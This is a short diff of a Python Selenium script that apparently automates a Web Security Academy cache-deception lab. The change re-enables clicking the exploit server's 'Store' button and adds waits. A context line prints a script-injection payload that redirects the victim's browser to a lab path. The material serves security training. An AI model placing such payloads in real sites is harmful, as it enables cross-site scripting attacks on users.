@@ -92,16 +92,20 @@ def main(lab_id=None, page_to_be_cached=None):
         body_textarea.send_keys(body)
         print(f"Replaced the Body textarea contents with \'<script>document.location='{lab_id}.web-security-academy.net/my-account/wcd.js'</script>'.")
 
-        # submit_solution = WebDriverWait(driver, 10).until(
-        #     EC.element_to_be_clickable(
-        #         (
-        #             By.XPATH,
-        #             "//*[self::a or self::button or @role='button']"
-        #             "[contains(normalize-space(.), 'Store')]",
-        #         )
-        #     )
-        # )
-        # click_visibly(driver, submit_solution, "Store")
+        time.sleep(3)  # Wait for the textarea to update before clicking the store button
+
+        submit_solution = WebDriverWait(driver, 10).until(
+            EC.element_to_be_clickable(
+                (
+                    By.XPATH,
+                    "//*[self::a or self::button or @role='button']"
+                    "[contains(normalize-space(.), 'Store')]",
+                )
+            )
+        )
+        click_visibly(driver, submit_solution, "Store")
+
+        time.sleep(3)  # Wait for the page to update after storing the exploit
 
         submit_solution = WebDriverWait(driver, 10).until(
             EC.element_to_be_clickable(
